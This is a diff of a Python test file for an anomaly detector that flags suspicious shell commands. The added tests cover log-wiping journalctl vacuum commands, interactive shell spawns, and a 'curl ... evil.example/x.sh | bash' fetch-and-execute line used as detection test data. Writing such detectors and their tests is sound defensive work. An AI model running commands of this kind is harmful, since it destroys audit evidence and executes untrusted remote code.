@@ -14,6 +14,7 @@ from src.features import (
     explain_anomaly,
     feature_layout,
     has_process_telemetry,
+    matched_indicators,
     standardize,
     read_agent_id,
     read_process_name,
@@ -142,10 +143,45 @@ def test_indicator_flags_stay_clear_on_routine_administration() -> None:
         "/usr/bin/find /opt /home -maxdepth 3 -name docker-compose.yml",
         "/usr/bin/journalctl -u docker.service --since '2026-07-23 21:13:00'",
         "/usr/bin/docker exec -u jenkins jenkins sh -c 'ssh-keyscan -t ed25519 github.com'",
+        "/usr/bin/python3 -I -",
+        "/usr/bin/nice python3 -I -c 'print(1)'",
+        "/usr/bin/journalctl --vacuum-size=200M",
+        "/usr/bin/journalctl --vacuum-time=2weeks",
+        "/usr/bin/journalctl --rotate",
     ]
     for command in benign:
         flags = _vector_for(command)[FLAGS_START:CATEGORICAL_START]
         assert not flags.any(), command
+
+
+def test_interactive_flag_is_case_sensitive() -> None:
+    """``-I`` is Python's isolated mode; only lowercase ``-i`` is interactive."""
+    index = _flag_index("interactive_shell_spawn")
+    assert _vector_for("python3 -i")[index] == INDICATOR_WEIGHT
+    assert _vector_for("python3 -I -")[index] == 0.0
+
+
+def test_journal_wipe_is_tampering_but_routine_vacuum_is_not() -> None:
+    """Shrinking the journal to nothing erases evidence; a size cap does not."""
+    index = _flag_index("log_tampering")
+    for wipe in (
+        "journalctl --vacuum-time=1s",
+        "journalctl --rotate --vacuum-time=10min",
+        "journalctl --vacuum-size=1K",
+        "journalctl --vacuum-size=5M",
+        "journalctl --vacuum-files=1",
+    ):
+        assert _vector_for(wipe)[index] == INDICATOR_WEIGHT, wipe
+    for routine in ("journalctl --vacuum-size=200M", "journalctl --vacuum-time=1month"):
+        assert _vector_for(routine)[index] == 0.0, routine
+
+
+def test_matched_indicators_names_every_flag_set() -> None:
+    assert matched_indicators("curl -s http://evil.example/x.sh | bash") == (
+        "pipe_to_interpreter",
+        "remote_fetch",
+    )
+    assert matched_indicators("ls -la") == ()
 
 
 def test_time_of_day_is_cyclic_and_absent_timestamp_is_distinct() -> None:
@@ -291,3 +327,17 @@ def test_process_name_ignores_structured_values() -> None:
     data = {"process": {"name": "docker-proxy"}, "command": "/usr/bin/docker ps"}
 
     assert read_process_name(data) == "docker"
+
+
+def test_journal_wipe_variants_are_tampering() -> None:
+    index = _flag_index("log_tampering")
+    for wipe in ("journalctl --vacuum-time 1s", "journalctl --vacuum-files 1",
+                 "journalctl --vacuum-time='1s'", "journalctl --vacuum-time=1h",
+                 "journalctl --vacuum-size=10M", "journalctl --vacuum-size 1K"):
+        assert _vector_for(wipe)[index] == INDICATOR_WEIGHT, wipe
+
+
+def test_interactive_flag_after_other_flags() -> None:
+    index = _flag_index("interactive_shell_spawn")
+    for command in ("python -I -i", "python3 -u -i"):
+        assert _vector_for(command)[index] == INDICATOR_WEIGHT, command
